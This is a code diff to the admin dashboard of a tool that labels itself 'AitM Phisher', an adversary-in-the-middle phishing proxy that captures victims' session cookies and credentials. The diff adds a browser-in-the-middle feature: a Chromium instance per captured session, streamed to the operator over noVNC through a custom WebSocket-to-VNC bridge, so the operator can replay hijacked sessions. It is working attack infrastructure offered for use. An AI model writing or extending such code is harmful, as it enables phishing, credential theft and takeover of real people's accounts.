@@ -21,7 +21,10 @@
 const fs = require('fs');
 const path = require('path');
 const http = require('http');
+const net = require('net');
+const crypto = require('crypto');
 const { Engine } = require('../src/main/engine');
+const { SessionBrowserManager } = require('../src/main/sessionbrowser');
 const { sessionWarnings, indicatorsFor } = require('../src/main/session-indicators');
 const Database = require('better-sqlite3');
 const { dataRoot, dataDir, certDir } = require('../src/main/paths');
@@ -87,6 +90,16 @@ const engine = new Engine({
 });
 
 function ts() { return new Date().toISOString().replace('T', ' ').slice(0, 19); }
+
+// Isolated session browsers (BitM): a real Chromium per session, streamed to the
+// operator through noVNC. Isolates the replay from the operator's own browser.
+const sb = new SessionBrowserManager({
+  engine,
+  dataDir: DATA,
+  baseDomain: setup.baseDomain,
+  chrome: process.env.AITM_CHROME || 'chromium',
+  onLog: (m) => console.log(`${ts()} [sb] ${m}`)
+});
 
 engine.on('log', (e) => {
   const msg = e && (e.message || e.detail || e.type);
@@ -647,7 +660,8 @@ body{-webkit-tap-highlight-color:transparent}
     chart:'<path d="M4 20V5"/><path d="M4 20h16"/><rect x="7" y="12" width="3" height="5" rx="1"/><rect x="12" y="8" width="3" height="9" rx="1"/><rect x="17" y="10.5" width="3" height="6.5" rx="1"/>',
     mail:'<rect x="3" y="5" width="18" height="14" rx="3"/><path d="M4.5 7.5l7.5 5.5 7.5-5.5"/>',
     inbox:'<path d="M4 4h16v16H4z"/><path d="M4 13h4l1.5 3h5L16 13h4"/>',
-    menu:'<line x1="4" y1="7" x2="20" y2="7"/><line x1="4" y1="12" x2="20" y2="12"/><line x1="4" y1="17" x2="20" y2="17"/>'
+    menu:'<line x1="4" y1="7" x2="20" y2="7"/><line x1="4" y1="12" x2="20" y2="12"/><line x1="4" y1="17" x2="20" y2="17"/>',
+    window:'<rect x="3" y="4" width="18" height="16" rx="2.5"/><path d="M3 9h18"/><circle cx="6.2" cy="6.5" r="0.9" fill="currentColor" stroke="none"/><circle cx="9" cy="6.5" r="0.9" fill="currentColor" stroke="none"/>'
   };
   function ic(n, s) { return '<svg class="i" viewBox="0 0 24 24" width="' + (s || 18) + '" height="' + (s || 18) + '" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round">' + (P[n] || '') + '</svg>'; }
 
@@ -852,7 +866,7 @@ body{-webkit-tap-highlight-color:transparent}
             '<td class="mono tnum">' + (s.cookie_count || 0) + '</td>' +
             '<td><span class="badge ' + (s.hasCreds ? 'ok' : 'dim') + '">' + escx(s.status) + '</span></td>' +
             '<td class="dim mono tnum">' + relAgo(s.last_seen) + '</td>' +
-            '<td><div class="actions"><button class="btn sm" data-live="' + escx(s.id) + '">' + ic('external', 13) + 'Live</button><button class="btn ghost sm" data-del="' + escx(s.id) + '" title="Delete session">' + ic('trash', 13) + '</button></div></td>' +
+            '<td><div class="actions"><button class="btn sm" data-live="' + escx(s.id) + '">' + ic('external', 13) + 'Live</button><button class="btn ghost sm" data-sb="' + escx(s.id) + '" title="Open in an isolated browser (noVNC)">' + ic('window', 13) + 'Browser</button><button class="btn ghost sm" data-del="' + escx(s.id) + '" title="Delete session">' + ic('trash', 13) + '</button></div></td>' +
           '</tr>';
         }).join('') : '<tr><td colspan="9">' + emptyState('sessions', 'No matching sessions', 'Adjust the filters or search.') + '</td></tr>') +
       '</tbody></table></div></section>';
@@ -1076,6 +1090,14 @@ body{-webkit-tap-highlight-color:transparent}
       window.open(r.url, '_blank', 'noreferrer');
     } catch (e) { toast('Open live failed', 'bad', e.message); }
   }
+  async function openBrowser(id) {
+    try {
+      toast('Starting isolated browser…', 'ok', String(id).slice(0, 8));
+      var r = await api('/api/session-browser/' + encodeURIComponent(id), { method: 'POST' });
+      window.open(r.viewer, '_blank', 'noreferrer');
+      toast('Isolated browser ready', 'ok', r.targetUrl || '');
+    } catch (e) { toast('Isolated browser failed', 'bad', e.message); }
+  }
   async function pollAutoplay() {
     if (!S.autoplay || S.paused) return;
     try {
@@ -1145,6 +1167,7 @@ body{-webkit-tap-highlight-color:transparent}
     var nv = t.closest && t.closest('[data-nav]'); if (nv && window.innerWidth <= 900) closeSidebar();
     var go = t.closest && t.closest('[data-go]'); if (go) { if (window.innerWidth <= 900) closeSidebar(); location.hash = '#/' + go.dataset.go; return; }
     var live = t.closest && t.closest('[data-live]'); if (live) { ev.preventDefault(); return openLive(live.dataset.live); }
+    var sbb = t.closest && t.closest('[data-sb]'); if (sbb) { ev.preventDefault(); return openBrowser(sbb.dataset.sb); }
     var cp = t.closest && t.closest('[data-copy]'); if (cp) { ev.preventDefault(); return copy(cp.dataset.copy, 'Copied'); }
     if (t.closest && t.closest('#oacSave')) {
       return api('/api/oauth/config', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ google: { clientId: ($('#oacId') || {}).value || '', clientSecret: ($('#oacSecret') || {}).value || '' } }) })
@@ -1374,6 +1397,23 @@ const admin = http.createServer(async (req, res) => {
       return json(r);
     } catch (err) { return json({ error: err.message }, 400); }
   }
+  // Isolated session browser (BitM)
+  if (u.pathname === '/api/session-browsers.json') return json(sb.list());
+  if (u.pathname.startsWith('/api/session-browser/')) {
+    const rest = u.pathname.slice('/api/session-browser/'.length);
+    const id = decodeURIComponent(rest.replace(/\/close$/, ''));
+    try {
+      if (rest.endsWith('/close')) { await sb.close(id); return json({ ok: true, id }); }
+      const d = await sb.open(id);
+      console.log(`${ts()} [admin] session browser ${id} -> vnc ${d && d.vncPort}`);
+      return json(d);
+    } catch (err) { return json({ error: err.message }, 400); }
+  }
+  if (u.pathname.startsWith('/novnc/')) return serveNovnc(u.pathname.slice('/novnc/'.length), res);
+  if (u.pathname === '/sb' || u.pathname.startsWith('/sb/')) {
+    const id = decodeURIComponent(u.pathname.replace(/^\/sb\/?/, '').replace(/\/$/, ''));
+    return send(200, 'text/html; charset=utf-8', sbViewer(id));
+  }
 
   // legacy paths (back-compat)
   if (u.pathname === '/sessions.json') return json(withReady(engine.listSessions(200, 0)));
@@ -1405,6 +1445,102 @@ const admin = http.createServer(async (req, res) => {
   if (u.pathname === '/' || u.pathname === '') return send(200, 'text/html; charset=utf-8', page());
   res.writeHead(302, { location: '/' }); res.end();
 });
+
+// ------------------------------------------------- isolated browser viewer
+
+const NOVNC_DIR = ['/usr/share/novnc', '/usr/share/webapps/novnc', path.join(ROOT, 'node_modules', 'novnc')]
+  .find((d) => { try { return fs.existsSync(path.join(d, 'vnc_lite.html')); } catch (e) { return false; } });
+const NOVNC_MIME = { '.html': 'text/html; charset=utf-8', '.js': 'text/javascript; charset=utf-8', '.mjs': 'text/javascript; charset=utf-8', '.css': 'text/css; charset=utf-8', '.json': 'application/json', '.svg': 'image/svg+xml', '.png': 'image/png', '.woff2': 'font/woff2' };
+
+function serveNovnc(rel, res) {
+  if (!NOVNC_DIR) { res.writeHead(500, { 'content-type': 'text/plain' }); return res.end('noVNC not installed in the image'); }
+  const clean = path.normalize(decodeURIComponent(rel || '')).replace(/^([.][.][/\\])+/, '');
+  const file = path.join(NOVNC_DIR, clean || 'vnc_lite.html');
+  fs.readFile(file, (err, buf) => {
+    if (err) { res.writeHead(404, { 'content-type': 'text/plain' }); return res.end('not found'); }
+    res.writeHead(200, { 'content-type': NOVNC_MIME[path.extname(file).toLowerCase()] || 'application/octet-stream', 'cache-control': 'no-cache' });
+    res.end(buf);
+  });
+}
+
+// noVNC's lite page connects to `wss://<same host>/<path>`; `path` is our ws route.
+function sbViewer(id) {
+  const pathParam = encodeURIComponent(`sb/${id}/ws`);
+  return '<!doctype html><meta charset="utf-8"><title>Session browser</title>'
+    + '<style>html,body{margin:0;height:100%;background:#0b0d12}iframe{border:0;width:100%;height:100%}</style>'
+    + `<iframe src="/novnc/vnc_lite.html?path=${pathParam}&autoconnect=1&resize=scale&reconnect=1&reconnect_delay=1500&show_dot=1"></iframe>`;
+}
+
+// RFB <-> operator websocket for a session. The WS payload is the raw RFB byte
+// stream, so we must frame server->client bytes as WS binary frames and unframe
+// client->server frames (this is what websockify does; we folded it in).
+function wsFrame(payload, opcode) {
+  const len = payload.length;
+  let header;
+  if (len < 126) header = Buffer.from([0x80 | opcode, len]);
+  else if (len < 65536) { header = Buffer.alloc(4); header[0] = 0x80 | opcode; header[1] = 126; header.writeUInt16BE(len, 2); }
+  else { header = Buffer.alloc(10); header[0] = 0x80 | opcode; header[1] = 127; header.writeUInt32BE(0, 2); header.writeUInt32BE(len, 6); }
+  return Buffer.concat([header, payload]);
+}
+
+admin.on('upgrade', (req, socket) => {
+  let pathname = '';
+  try { pathname = new URL(req.url, 'http://x').pathname; } catch (e) { return socket.destroy(); }
+  const m = /^\/sb\/([^/]+)\/ws$/.exec(pathname);
+  if (!m) return socket.destroy();
+  const rec = sb.get(decodeURIComponent(m[1]));
+  if (!rec) { socket.destroy(); return; }
+  const accept = crypto.createHash('sha1').update(String(req.headers['sec-websocket-key'] || '') + '258EAFA5-E914-47DA-95CA-C5AB0DC85B11').digest('base64');
+  socket.write('HTTP/1.1 101 Switching Protocols\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Accept: ' + accept + '\r\n\r\n');
+  socket.setNoDelay(true);
+
+  const vnc = net.connect(rec.vncPort, '127.0.0.1', () => { /* ready */ });
+  vnc.setNoDelay(true);
+  rec.wss = (rec.wss || 0) + 1;
+  rec.lastActivity = Date.now();
+  let closed = false;
+  const done = () => {
+    if (closed) return;
+    closed = true;
+    rec.wss = Math.max(0, (rec.wss || 1) - 1); rec.lastActivity = Date.now();
+    try { vnc.destroy(); } catch (e) { /* */ }
+    try { socket.destroy(); } catch (e) { /* */ }
+  };
+
+  // server -> client: wrap each RFB chunk in one WS binary frame
+  vnc.on('data', (buf) => { if (!closed) { try { socket.write(wsFrame(buf, 0x2)); } catch (e) { done(); } } });
+
+  // client -> server: unframe WS messages -> RFB
+  let acc = Buffer.alloc(0);
+  socket.on('data', (chunk) => {
+    acc = Buffer.concat([acc, chunk]);
+    while (acc.length >= 2) {
+      const b0 = acc[0], b1 = acc[1];
+      const op = b0 & 0x0f, masked = b1 & 0x80;
+      let len = b1 & 0x7f, off = 2;
+      if (len === 126) { if (acc.length < 4) return; len = acc.readUInt16BE(2); off = 4; }
+      else if (len === 127) { if (acc.length < 10) return; len = acc.readUInt32BE(2) * 0x100000000 + acc.readUInt32BE(6); off = 10; }
+      const maskOff = off, payOff = masked ? off + 4 : off;
+      if (acc.length < payOff + len) return;
+      let payload = acc.slice(payOff, payOff + len);
+      if (masked) {
+        const key = acc.slice(maskOff, maskOff + 4);
+        const un = Buffer.allocUnsafe(len);
+        for (let i = 0; i < len; i++) un[i] = payload[i] ^ key[i & 3];
+        payload = un;
+      }
+      acc = acc.slice(payOff + len);
+      if (op === 0x8) { try { socket.write(wsFrame(Buffer.alloc(0), 0x8)); } catch (e) { /* */ } return done(); }
+      else if (op === 0x9) { try { socket.write(wsFrame(payload, 0xA)); } catch (e) { /* */ } }
+      else if (op === 0xA) { /* pong */ }
+      else { try { vnc.write(payload); } catch (e) { /* */ } }
+    }
+  });
+
+  vnc.on('close', done); socket.on('close', done);
+  vnc.on('error', done); socket.on('error', done);
+});
+
 
 // -------------------------------------------------------------------- boot
 
@@ -1438,6 +1574,7 @@ function startCertRenewal() {
 (async () => {
   console.log(`AitM Phisher (headless)  home=${dataRoot()}  domain=${setup.baseDomain}`);
   await engine.start();
+  sb.start();
   startCertRenewal();
   console.log(`${ts()} [boot] proxy listening :${engine.httpsPort} (https) and :${engine.httpPort} (http)`);
   console.log(`${ts()} [boot] dashboard auth: user "${ADMIN_USER}" (password from ${ADMIN_PASS_SRC})`);
@@ -1457,6 +1594,7 @@ async function shutdown(signal) {
   closing = true;
   console.log(`${ts()} [shutdown] ${signal}`);
   try { admin.close(); } catch (e) { /* */ }
+  try { await sb.stop(); } catch (e) { /* */ }
   try { await engine.stop(); } catch (e) { /* */ }
   process.exit(0);
 }
